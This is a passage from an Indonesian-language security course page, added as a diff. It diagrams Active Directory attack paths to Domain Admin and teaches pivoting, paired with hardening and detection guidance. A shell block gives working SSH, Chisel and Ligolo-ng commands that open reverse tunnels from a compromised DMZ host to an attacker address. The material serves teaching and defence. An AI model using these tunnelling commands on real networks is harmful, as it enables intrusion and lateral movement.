+        <text x="26" y="25" font-family="IBM Plex Mono, monospace" font-size="10" fill="#6b7280">BLOODHOUND GRAPH — CORP.LOCAL (SIMULASI JALUR KOMPROMI → DOMAIN ADMIN)</text>
+
+        <!-- PATH A: Kerberoasting (y=70) -->
+        <path id="cs4c-eA1" d="M 170 156 C 201 156, 201 70, 232 70" fill="none" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <line id="cs4c-eA2" x1="392" y1="70" x2="454" y2="70" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <path id="cs4c-eA3" d="M 604 70 C 634 70, 634 150, 664 150" fill="none" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+
+        <!-- PATH B: Pass-the-Hash / Cache (y=175) -->
+        <line id="cs4c-eB1" x1="170" y1="175" x2="232" y2="175" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <line id="cs4c-eB2" x1="392" y1="175" x2="454" y2="175" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <line id="cs4c-eB3" x1="604" y1="175" x2="664" y2="175" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+
+        <!-- PATH C: AD CS ESC1 (y=280) -->
+        <path id="cs4c-eC1" d="M 170 194 C 201 194, 201 280, 232 280" fill="none" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <line id="cs4c-eC2" x1="392" y1="280" x2="454" y2="280" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+        <path id="cs4c-eC3" d="M 604 280 C 634 280, 634 200, 664 200" fill="none" stroke="#f87171" stroke-width="2.5" stroke-dasharray="6 4"/>
+
+        <!-- Edge label pills (placed strictly in 62px gaps!) -->
+        <g id="cs4c-lblA">
+          <rect x="395" y="45" width="56" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.45)" stroke-width="1"/>
+          <text id="cs4c-txtA" x="423" y="57" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">TGS RC4</text>
+        </g>
+        <g id="cs4c-lblB">
+          <rect x="395" y="150" width="56" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.45)" stroke-width="1"/>
+          <text id="cs4c-txtB" x="423" y="162" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">PtH/NTLM</text>
+        </g>
+        <g id="cs4c-lblC">
+          <rect x="395" y="255" width="56" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.45)" stroke-width="1"/>
+          <text id="cs4c-txtC" x="423" y="267" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">ESC1 SAN</text>
+        </g>
+
+        <!-- BLOCK markers (toggled via JS) -->
+        <g id="cs4c-blkA" opacity="0">
+          <circle cx="423" cy="70" r="10" fill="#14532d" stroke="#4ade80" stroke-width="1.5"/>
+          <text x="423" y="73.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10" font-weight="700" fill="#86efac">✕</text>
+        </g>
+        <g id="cs4c-blkB" opacity="0">
+          <circle cx="423" cy="175" r="10" fill="#14532d" stroke="#4ade80" stroke-width="1.5"/>
+          <text x="423" y="178.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10" font-weight="700" fill="#86efac">✕</text>
+        </g>
+        <g id="cs4c-blkC" opacity="0">
+          <circle cx="423" cy="280" r="10" fill="#14532d" stroke="#4ade80" stroke-width="1.5"/>
+          <text x="423" y="283.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10" font-weight="700" fill="#86efac">✕</text>
+        </g>
+
+        <!-- Col 1: Compromised User -->
+        <g id="cs4c-nStart">
+          <rect x="28" y="128" width="142" height="94" rx="10" fill="#1f181c" stroke="#f59e0b" stroke-width="1.8"/>
+          <text x="99" y="151" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#fde68a">FOOTHOLD AWAL</text>
+          <text x="99" y="174" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="13" font-weight="700" fill="#f3f4f6">budi@corp.local</text>
+          <text x="99" y="192" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#9ca3af">Domain User biasa</text>
+          <text x="99" y="207" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#6b7280">IP: 10.10.20.42</text>
+        </g>
+
+        <!-- Col 2: Pivot Nodes -->
+        <g id="cs4c-nA1">
+          <rect id="cs4c-rA1" x="232" y="34" width="160" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="312" y="57" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#c4b5fd">SPN SERVICE ACCOUNT</text>
+          <text x="312" y="76" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">svc_erp</text>
+          <text x="312" y="94" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">RC4 • Pass manual 10 ch</text>
+        </g>
+        <g id="cs4c-nB1">
+          <rect id="cs4c-rB1" x="232" y="139" width="160" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="312" y="162" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#93c5fd">WORKSTATION ADMIN</text>
+          <text x="312" y="181" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">wks-014.corp.local</text>
+          <text x="312" y="199" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">Cached NTLM / Session</text>
+        </g>
+        <g id="cs4c-nC1">
+          <rect id="cs4c-rC1" x="232" y="244" width="160" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="312" y="267" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#fde68a">AD CS TEMPLATE</text>
+          <text x="312" y="286" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">UserAuth-Legacy</text>
+          <text x="312" y="304" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">ENROLLEE_SUPPLIES_SUBJ</text>
+        </g>
+
+        <!-- Col 3: Intermediate Targets -->
+        <g id="cs4c-nA2">
+          <rect id="cs4c-rA2" x="454" y="34" width="150" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="529" y="57" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#c4b5fd">TIER 1 APP SERVER</text>
+          <text x="529" y="76" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">app-srv01</text>
+          <text x="529" y="94" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">10.10.30.18 (Akses DA)</text>
+        </g>
+        <g id="cs4c-nB2">
+          <rect id="cs4c-rB2" x="454" y="139" width="150" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="529" y="162" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#93c5fd">AKUN PRIVILEGED</text>
+          <text x="529" y="181" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">adm-tier0</text>
+          <text x="529" y="199" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">Delegasi / NTLM Hash</text>
+        </g>
+        <g id="cs4c-nC2">
+          <rect id="cs4c-rC2" x="454" y="244" width="150" height="72" rx="9" fill="#1a1722" stroke="rgba(248,113,113,0.6)" stroke-width="1.4"/>
+          <text x="529" y="267" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" fill="#fde68a">CERTIFICATE AUTH</text>
+          <text x="529" y="286" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="600" fill="#e5e7eb">CA01 (Tier 0)</text>
+          <text x="529" y="304" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">Forge Cert → Admin</text>
+        </g>
+
+        <!-- Col 4: Domain Controller / Crown Jewel -->
+        <g id="cs4c-nDA">
+          <rect id="cs4c-rDA" x="664" y="112" width="130" height="126" rx="12" fill="#231215" stroke="#f87171" stroke-width="2.2"/>
+          <text id="cs4c-daTag" x="729" y="138" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#fca5a5">EXPOSED</text>
+          <text x="729" y="162" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="14" font-weight="700" fill="#f9fafb">DC01 / DA</text>
+          <text x="729" y="182" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#d1d5db">10.10.40.10</text>
+          <text x="729" y="200" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">krbtgt • DCSync</text>
+          <text x="729" y="218" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#9ca3af">Entra Sync (T0)</text>
+        </g>
+
+        <!-- Legend bar -->
+        <rect x="26" y="334" width="768" height="24" rx="6" fill="rgba(255,255,255,0.03)" stroke="rgba(255,255,255,0.06)"/>
+        <line x1="42" y1="346" x2="72" y2="346" stroke="#f87171" stroke-width="2.5" stroke-dasharray="5 3"/>
+        <text x="80" y="349.5" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#d1d5db">Jalur Serangan Aktif</text>
+        <line x1="250" y1="346" x2="280" y2="346" stroke="#4ade80" stroke-width="2.5"/>
+        <text x="288" y="349.5" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#86efac">Terputus oleh Kontrol Blue Team</text>
+        <text x="780" y="349.5" text-anchor="end" font-family="IBM Plex Mono, monospace" font-size="9" fill="#6b7280">AD Tiering: 0 / 1 / 2</text>
+      </svg>
+
+      <div class="cs-console" id="cs4c-console">Status: Belum ada kontrol aktif — seluruh 3 jalur serangan (Kerberoasting, Pass-the-Hash, AD CS ESC1) terbuka dari akun budi@corp.local menuju Domain Admin.</div>
+    </div>
+  </div>
+
+  <div class="callout tip">
+    <span class="cico">🛡️</span>
+    <div class="ctxt">
+      <strong>5 Pilar Pertahanan AD &amp; Deteksi Honeyuser</strong>
+      (1) <strong>AD Tiering (0/1/2)</strong>: pisahkan akun admin DC/CA/Entra Connect (Tier 0) dari server aplikasi (Tier 1) dan workstation (Tier 2). (2) <strong>gMSA + AES-256</strong>: password acak 240 byte (sekitar 120 karakter UTF-16) dengan rotasi otomatis membuat Kerberoasting nyaris mustahil. (3) <strong>Protected Users</strong>: menonaktifkan NTLM, RC4, dan delegasi untuk akun Tier 0. (4) <strong>Windows LAPS</strong>: password admin lokal unik per host. (5) <strong>AD Honeyuser</strong>: buat 1 akun palsu bernama menarik (mis. <code>svc_backup_admin</code>) dengan SPN fiktif dan nol izin — satu Event <code>4769</code> ke akun tersebut = indikator kuat penyusup aktif!
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.3</h3>
+    <p>Active Directory harus diamankan sebagai <em>graf identitas</em>, bukan sekadar daftar host yang di-patch. Mengklasifikasikan Domain Controller, AD CS, dan server Entra Connect sebagai aset <strong>Tier 0</strong> lalu memutus edge berisiko (RC4, NTLM caching, ESC1) melumpuhkan jalur eskalasi tanpa exploit.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Di graf interaktif di atas, aktifkan hanya <code>gMSA + AES-256</code>. Mengapa Domain Admin tetap berstatus <em>KRITIS</em>? Hubungkan dengan prinsip <em>shortest path to DA</em>.</li>
+      <li><strong>Latihan 2:</strong> Jelaskan perbedaan deteksi SIEM antara Event ID <code>4768</code> (AS-REP Roasting), <code>4769</code> RC4 <code>0x17</code> (Kerberoasting), dan <code>4662</code> (DCSync).</li>
+      <li><strong>Latihan 3:</strong> Petakan 1 alasan mengapa server <em>Entra Connect (AD Sync)</em> on-premises tidak boleh dikelola menggunakan akun Tier 1/Tier 2.</li>
+    </ul>
+  </div>
+</div><!-- /cs4c -->
+
+<!-- =========================================================================
+     4.4 PIVOTING, TUNNELING & LATERAL MOVEMENT
+     ========================================================================= -->
+<div class="sub" id="cs4d">
+  <div class="subtit"><span class="ac">4.4</span> Pivoting, Tunneling &amp; Lateral Movement <span class="subid">// jump host, SSH/Chisel/Ligolo-ng &amp; micro-segmentation</span></div>
+
+  <div class="prose">
+    <p>Ketika server web di <strong>DMZ</strong> (<code>10.10.20.15</code>) dikompromikan dalam simulasi Red Team berizin, subnet database (<code>10.10.30.0/24</code>) dan Domain Controller (<code>10.10.40.0/24</code>) biasanya tidak dapat diakses langsung dari luar. Karena host DMZ bersifat <em>dual-homed</em> atau memiliki rute ke jaringan dalam, penyerang memanfaatkannya sebagai <strong>jump host</strong> untuk membangun terowongan (<em>pivoting/tunneling</em>) dan melakukan <em>lateral movement</em>.</p>
+
+    <h4>Perbandingan Metode Tunneling Utama</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Tool / Metode</th>
+          <th>Kelebihan &amp; Skenario Utama</th>
+          <th>Catatan / Keterbatasan</th>
+          <th>Tingkat Deteksi</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>SSH Tunnel</td>
+          <td>Bawaan hampir semua OS modern (<code>-L</code> local forward, <code>-R</code> reverse, <code>-D</code> SOCKS5).</td>
+          <td>Butuh akun/key SSH valid; bisa dimatikan via <code>sshd_config</code>.</td>
+          <td><span class="cs-badge-amber">Sedang</span></td>
+        </tr>
+        <tr>
+          <td>Chisel</td>
+          <td>Satu biner ringan berbasis HTTP/WebSocket sehingga mudah melintasi firewall port <code>443</code>.</td>
+          <td>Berbasis SOCKS5 — membutuhkan <em>proxychains</em> (TCP connect only).</td>
+          <td><span class="cs-badge-amber">Sedang</span></td>
+        </tr>
+        <tr>
+          <td>Ligolo-ng</td>
+          <td>Membuat antarmuka virtual <code>tun</code> native di mesin penguji sehingga Nmap SYN/ICMP berjalan langsung.</td>
+          <td>Butuh hak tambah rute (<code>ip route add</code>); lebih cepat dari SOCKS5.</td>
+          <td><span class="cs-badge-blue">Rendah&ndash;Sedang</span></td>
+        </tr>
+        <tr>
+          <td>Sliver / Mythic</td>
+          <td>Framework C2 modern dengan transport mTLS/DNS untuk simulasi Red Team resmi.</td>
+          <td>Hanya untuk engagement Red Team dengan izin tertulis &amp; RoE ketat!</td>
+          <td><span class="cs-badge-purple">Bervariasi</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">pivoting_lab_examples.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. SSH Local Port Forward: tarik DB internal (10.10.30.21:5432) ke localhost:15432</span>
+<span class="fn">ssh</span> -L 15432:10.10.30.21:5432 user@10.10.20.15
+
+<span class="cm"># 2. SSH Dynamic SOCKS5 Proxy (pakai bersama proxychains -sT)</span>
+<span class="fn">ssh</span> -D 1080 -N user@10.10.20.15
+
+<span class="cm"># 3. Chisel (SOCKS5 lewat HTTP/WebSocket menuju port 443 di listener lab)</span>
+./chisel server -p 443 --reverse                    <span class="cm"># di mesin penguji (198.51.100.77)</span>
+./chisel client 198.51.100.77:443 R:socks           <span class="cm"># di jump host (10.10.20.15, izin RoE!)</span>
+
+<span class="cm"># 4. Ligolo-ng (antarmuka tun native — tanpa proxychains!)</span>
+<span class="fn">sudo ip tuntap</span> add user kali mode tun ligolo &amp;&amp; <span class="fn">sudo ip link</span> set ligolo up
+./proxy -selfcert -laddr 0.0.0.0:11601              <span class="cm"># lalu: sudo ip route add 10.10.30.0/24 dev ligolo</span>
+./agent -connect 198.51.100.77:11601 -ignore-cert   <span class="cm"># di jump host DMZ (izin RoE!)</span></pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Pivoting Tunnel vs Zero-Trust Micro-Segmentation</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Bandingkan bagaimana <strong>Flat Corporate LAN</strong> memberi penyerang jalur bebas dari jump host DMZ ke seluruh server internal, sementara <strong>Zero-Trust Micro-Segmentation</strong> mengurung <em>blast radius</em> secara ketat di batas DMZ.</p>
+      <div class="cs-ctrl-row" id="cs4d-mode-btns">
+        <button class="cs-pill-btn active" data-mode="flat">✕ Flat Corporate LAN (Vulnerable)</button>
+        <button class="cs-pill-btn" data-mode="micro">✓ Zero-Trust Micro-Segmentation (Protected)</button>
+        <span style="margin-left:auto;" class="cs-badge-red" id="cs4d-badge">BLAST RADIUS: 95% (KRITIS)</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:14px;">
+        <div class="cs-meter-fill" id="cs4d-meter" style="width:95%;background:var(--coral);"></div>
+      </div>
+
+      <svg id="cs4d-piv-svg" viewBox="0 0 820 380" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Perbandingan arsitektur pivoting tunnel di flat LAN dan micro-segmentation" style="width:100%;max-width:820px;height:auto;display:block;margin:0 auto 14px;">
+        <rect x="4" y="4" width="812" height="372" rx="14" fill="#0d0e14" stroke="rgba(255,255,255,0.09)" stroke-width="1"/>
+
+        <!-- Firewall pills above vertical bars -->
+        <rect x="164" y="10" width="58" height="20" rx="5" fill="#1e293b" stroke="rgba(148,163,184,0.35)"/>
+        <text x="193" y="23.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="600" fill="#e2e8f0">FW-1</text>
+
+        <rect x="391" y="10" width="72" height="20" rx="5" fill="#1e293b" stroke="rgba(148,163,184,0.35)"/>
+        <text x="427" y="23.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="600" fill="#e2e8f0">FW-2 (E-W)</text>
+
+        <!-- Zone 1: External -->
+        <rect x="20" y="36" width="144" height="296" rx="10" fill="rgba(248,113,113,0.04)" stroke="rgba(248,113,113,0.28)" stroke-dasharray="5 3"/>
+        <text x="92" y="56" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#fca5a5">EXTERNAL / C2</text>
+        <rect x="32" y="144" width="120" height="88" rx="9" fill="#231215" stroke="#f87171" stroke-width="1.6"/>
+        <text x="92" y="168" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12" font-weight="700" fill="#f9fafb">Attacker / C2</text>
+        <text x="92" y="187" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#fca5a5">198.51.100.77</text>
+        <text x="92" y="205" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#9ca3af">chisel / ligolo</text>
+        <text x="92" y="219" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#9ca3af">:443 / :11601</text>
+
+        <!-- Vertical FW-1 -->
+        <rect id="cs4d-fw1-bar" x="186" y="46" width="14" height="276" rx="4" fill="#3f1d24" stroke="#f87171" stroke-width="1.2"/>
+
+        <!-- Zone 2: DMZ -->
+        <rect x="220" y="36" width="174" height="296" rx="10" fill="rgba(245,158,11,0.04)" stroke="rgba(245,158,11,0.28)"/>
+        <text x="307" y="56" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#fde68a">DMZ (10.10.20.0/24)</text>
+        <rect id="cs4d-dmz-box" x="235" y="138" width="144" height="100" rx="9" fill="#211b12" stroke="#f59e0b" stroke-width="1.8"/>
+        <text x="307" y="162" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#fef3c7">web-dmz01</text>
+        <text x="307" y="179" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#fde68a">10.10.20.15 (Jump)</text>
+        <text x="307" y="198" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#cbd5e1">Kompromi awal (Web)</text>
+        <text x="307" y="216" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#9ca3af">Dual-homed / Egress</text>
+
+        <!-- Vertical FW-2 -->
+        <rect id="cs4d-fw2-bar" x="420" y="46" width="14" height="276" rx="4" fill="#3f1d24" stroke="#f87171" stroke-width="1.2"/>
+
+        <!-- Zone 3: Private VLANs -->
+        <rect x="458" y="36" width="342" height="296" rx="10" fill="rgba(96,165,250,0.04)" stroke="rgba(96,165,250,0.28)"/>
+        <text x="629" y="56" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#93c5fd">INTERNAL VLANS (PRIVATE / TIER 0)</text>
+
+        <!-- DB server -->
+        <rect id="cs4d-db-box" x="572" y="74" width="210" height="68" rx="9" fill="#231215" stroke="#f87171" stroke-width="1.6"/>
+        <text x="677" y="97" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#f3f4f6">db-prod01 (PostgreSQL)</text>
+        <text x="677" y="114" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#d1d5db">10.10.30.21  •  TCP :5432</text>
+        <text id="cs4d-db-sub" x="677" y="130" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">TEREKSPOS PENUH</text>
+
+        <!-- File server -->
+        <rect id="cs4d-fs-box" x="572" y="160" width="210" height="68" rx="9" fill="#231215" stroke="#f87171" stroke-width="1.6"/>
+        <text x="677" y="183" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#f3f4f6">filesvr01 (SMB / SSH)</text>
+        <text x="677" y="200" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#d1d5db">10.10.30.40  •  :445 / :22</text>
+        <text id="cs4d-fs-sub" x="677" y="216" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">LATERAL MOVEMENT</text>
+
+        <!-- Domain Controller -->
+        <rect id="cs4d-dc-box" x="572" y="246" width="210" height="68" rx="9" fill="#231215" stroke="#f87171" stroke-width="1.6"/>
+        <text x="677" y="269" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="12.5" font-weight="700" fill="#f3f4f6">dc01.corp.local (AD)</text>
+        <text x="677" y="286" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#d1d5db">10.10.40.10  •  :389 / :3389</text>
+        <text id="cs4d-dc-sub" x="677" y="302" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">DOMAIN TAKEOVER</text>
+
+        <!-- Flow 0: Reverse Tunnel web-dmz01 -> Attacker -->
+        <line id="cs4d-fTun" x1="235" y1="188" x2="152" y2="188" stroke="#f87171" stroke-width="2.6" stroke-dasharray="6 4"/>
+        <rect id="cs4d-fTun-pill" x="155" y="156" width="76" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.5)"/>
+        <text id="cs4d-fTun-txt" x="193" y="168" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">REV :11601</text>
+
+        <!-- Flow 1: DMZ -> DB (:5432) -->
+        <path id="cs4d-fDB" d="M 379 166 C 460 166, 480 108, 572 108" fill="none" stroke="#f87171" stroke-width="2.4" stroke-dasharray="6 4"/>
+        <rect id="cs4d-fDB-pill" x="470" y="92" width="84" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.5)"/>
+        <text id="cs4d-fDB-txt" x="512" y="104" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">ANY → :5432</text>
+
+        <!-- Flow 2: DMZ -> File Server (:445/:22) -->
+        <line id="cs4d-fFS" x1="379" y1="194" x2="572" y2="194" stroke="#f87171" stroke-width="2.4" stroke-dasharray="6 4"/>
+        <rect id="cs4d-fFS-pill" x="470" y="170" width="84" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.5)"/>
+        <text id="cs4d-fFS-txt" x="512" y="182" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">:445 / :22</text>
+
+        <!-- Flow 3: DMZ -> DC (:389/:3389) -->
+        <path id="cs4d-fDC" d="M 379 216 C 460 216, 480 280, 572 280" fill="none" stroke="#f87171" stroke-width="2.4" stroke-dasharray="6 4"/>
+        <rect id="cs4d-fDC-pill" x="470" y="256" width="84" height="17" rx="4" fill="#1b1418" stroke="rgba(248,113,113,0.5)"/>
+        <text id="cs4d-fDC-txt" x="512" y="268" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#fca5a5">:389 / :3389</text>
+
+        <!-- Block shields (hidden in flat mode) -->
+        <g id="cs4d-blk-tun" opacity="0">
+          <circle cx="193" cy="188" r="11" fill="#14532d" stroke="#4ade80" stroke-width="1.6"/>
+          <text x="193" y="191.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10.5" font-weight="700" fill="#86efac">✕</text>
+        </g>
+        <g id="cs4d-blk-fs" opacity="0">
+          <circle cx="427" cy="194" r="11" fill="#14532d" stroke="#4ade80" stroke-width="1.6"/>
+          <text x="427" y="197.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10.5" font-weight="700" fill="#86efac">✕</text>
+        </g>
+        <g id="cs4d-blk-dc" opacity="0">
+          <circle cx="427" cy="224" r="11" fill="#14532d" stroke="#4ade80" stroke-width="1.6"/>
+          <text x="427" y="227.5" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="10.5" font-weight="700" fill="#86efac">✕</text>
+        </g>
+
+        <!-- Bottom Legend -->
+        <rect x="20" y="344" width="780" height="24" rx="6" fill="rgba(255,255,255,0.03)" stroke="rgba(255,255,255,0.06)"/>
+        <line x1="36" y1="356" x2="66" y2="356" stroke="#f87171" stroke-width="2.4" stroke-dasharray="5 3"/>
+        <text x="74" y="359.5" font-family="IBM Plex Mono, monospace" font-size="9" fill="#fca5a5">Tunnel / Lateral Rentan</text>
+        <line x1="258" y1="356" x2="288" y2="356" stroke="#2dd4bf" stroke-width="2.4"/>
+        <text x="296" y="359.5" font-family="IBM Plex Mono, monospace" font-size="9" fill="#99f6e4">Allowlist Aplikasi (:5432)</text>
+        <text x="784" y="359.5" text-anchor="end" font-family="IBM Plex Mono, monospace" font-size="9" fill="#86efac">✕ Diblokir FW Egress / East-West</text>
+      </svg>
+
+      <div class="cs-console" id="cs4d-console">Mode Flat Corporate LAN: web-dmz01 (10.10.20.15) bebas membangun reverse tunnel ke 198.51.100.77:11601 tanpa diblokir egress filter, lalu melompat ke DB (:5432), File Server (:445/:22), dan Domain Controller (:389/:3389).</div>
+    </div>
+  </div>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ Konfigurasi Egress &amp; SSH Terbuka</div>
+      <div class="cmpb"><pre># /etc/ssh/sshd_config (default longgar)
+AllowTcpForwarding yes
+PermitTunnel yes
+
+# Firewall DMZ: izinkan outbound ANY
+# Server web bebas scan subnet AD :445 / :389</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ Hardening Non-Bastion &amp; Egress Allowlist</div>
+      <div class="cmpb"><pre># /etc/ssh/sshd_config (server non-bastion)
+AllowTcpForwarding no
+PermitTunnel no
+
+# Firewall DMZ: deny-by-default outbound
+# East-West: hanya izinkan 10.10.20.15 → 10.10.30.21:5432</pre></div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Tanda-Tanda Pivot &amp; Tunneling untuk Blue Team (MITRE ATT&amp;CK)</h4>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Sumber Log</th>
+          <th>Pola Anomali yang Memicu Alert</th>
+          <th>MITRE ATT&amp;CK</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>Firewall / Zeek</td>
+          <td>Koneksi TLS/SSH bertahan berjam-jam ke 1 IP baru (<em>reverse tunnel</em>) atau beaconing periodik (tiap 60 dtk &plusmn; jitter).</td>
+          <td><code>T1572</code> Protocol Tunnel</td>
+        </tr>
+        <tr>
+          <td>Sysmon ID 3 / EDR</td>
+          <td>Server web di DMZ tiba-tiba memindai port <code>445</code>, <code>3389</code>, atau <code>389</code> di subnet internal.</td>
+          <td><code>T1021</code> Remote Services</td>
+        </tr>
+        <tr>
+          <td>Windows Security</td>
+          <td>Lonjakan <strong>Logon Type 3</strong> (network) atau <strong>Type 10</strong> (RDP) dari 1 host ke banyak server dalam hitungan menit.</td>
+          <td><code>T1550</code> Use Alt Auth</td>
+        </tr>
+        <tr>
+          <td>Proxy / TLS Log</td>
+          <td>Koneksi keluar dengan sertifikat <em>self-signed</em> (ciri default <code>ligolo-ng</code>/<code>chisel</code>) ke port non-standar.</td>
+          <td><code>T1071</code> App Layer Proto</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="callout warn">
+    <span class="cico">🧹</span>
+    <div class="ctxt">
+      <strong>Disiplin Cleanup Pasca-Pengujian (Wajib RoE)</strong>
+      Saat sesi pentest atau simulasi Red Team berakhir, segera hapus seluruh artefak: biner <code>agent</code>/<code>chisel</code> di jump host, antarmuka/rute virtual <code>tun</code>, akun uji sementara, dan dump sementara di <code>/tmp</code>. Verifikasi bersama tim IT memakai <em>change log</em> — meninggalkan biner tunnel aktif di produksi sama dengan menanam celah keamanan baru!
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.4</h3>
